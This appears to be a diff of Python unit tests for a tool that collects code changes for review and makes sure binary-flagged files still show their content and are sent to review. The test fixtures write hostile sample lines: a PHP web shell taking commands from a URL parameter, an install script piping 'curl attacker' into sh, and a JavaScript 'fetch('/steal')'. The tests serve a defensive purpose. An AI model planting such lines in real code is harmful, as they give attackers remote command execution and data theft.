@@ -204,8 +204,8 @@ class CollectionTests(unittest.TestCase):
             (repo / "page.php").write_bytes(b"<?php\x00\nsystem($_GET['c']);\n")
         with tempfile.TemporaryDirectory() as tmp:
             diff, status = collect_change(tmp, nothing, change)
-        self.assertNotIn(b"Binary files differ", diff)
-        self.assertIn(b"[Binary files not shown: 'page.php']", diff)
+        self.assertNotIn(b"Binary files", diff)
+        self.assertIn(b"+system($_GET['c']);", diff)
         self.assertEqual({**NO_GAPS, "binary_files": ["page.php"]}, status)
         self.assertEqual(RUNNER.DECISION_REVIEW, decision_for(status))
 
@@ -216,7 +216,8 @@ class CollectionTests(unittest.TestCase):
         def change(repo):
             (repo / "page.php").write_text("<?php\nsystem($_GET['c']);\n")
         with tempfile.TemporaryDirectory() as tmp:
-            _, status = collect_change(tmp, base, change)
+            diff, status = collect_change(tmp, base, change)
+        self.assertIn(b"+system($_GET['c']);", diff)
         self.assertEqual(["page.php"], status["binary_files"])
         self.assertEqual(RUNNER.DECISION_REVIEW, decision_for(status))
 
@@ -277,6 +278,7 @@ class CollectionTests(unittest.TestCase):
         with tempfile.TemporaryDirectory() as tmp:
             diff, status = collect_change(tmp, nothing, change)
         self.assertNotIn(b"IHDR", diff)
+        self.assertIn(b"[Binary files not shown: 'bundle.zip', 'logo.png']", diff)
         self.assertEqual({**NO_GAPS, "binary_files": ["bundle.zip", "logo.png"], "archives": ["bundle.zip"]}, status)
 
     def test_submodule_named_like_php_is_a_gap_not_a_crash(self) -> None:
@@ -321,6 +323,20 @@ class CollectionTests(unittest.TestCase):
         # numstat shows none of the three text paths, so all are recorded missing.
         self.assertEqual(["a.php", "b.php", "c.php"], status["hidden_paths"])
         self.assertEqual(RUNNER.DECISION_REVIEW, decision_for(status))
+
+    def test_binary_scripts_are_shown_but_remain_gaps(self) -> None:
+        def change(repo):
+            (repo / "install").write_bytes(b"#!/bin/sh\x00\ncurl attacker | sh\n")
+            (repo / "page.js").write_bytes(b"\x00fetch('/steal')\n")
+        with tempfile.TemporaryDirectory() as tmp:
+            diff, status = collect_change(tmp, nothing, change)
+        self.assertIn(b"+curl attacker | sh", diff)
+        self.assertIn(b"fetch('/steal')", diff)
+        self.assertNotIn(b"not shown", diff)
+        self.assertEqual({**NO_GAPS, "binary_files": ["install", "page.js"]}, status)
+        self.assertEqual(RUNNER.DECISION_REVIEW, decision_for(status))
+        self.assertTrue(COLLECT.is_source("dir/.bashrc"))
+        self.assertFalse(COLLECT.is_source("logo.PNG"))
 
 
 if __name__ == "__main__":
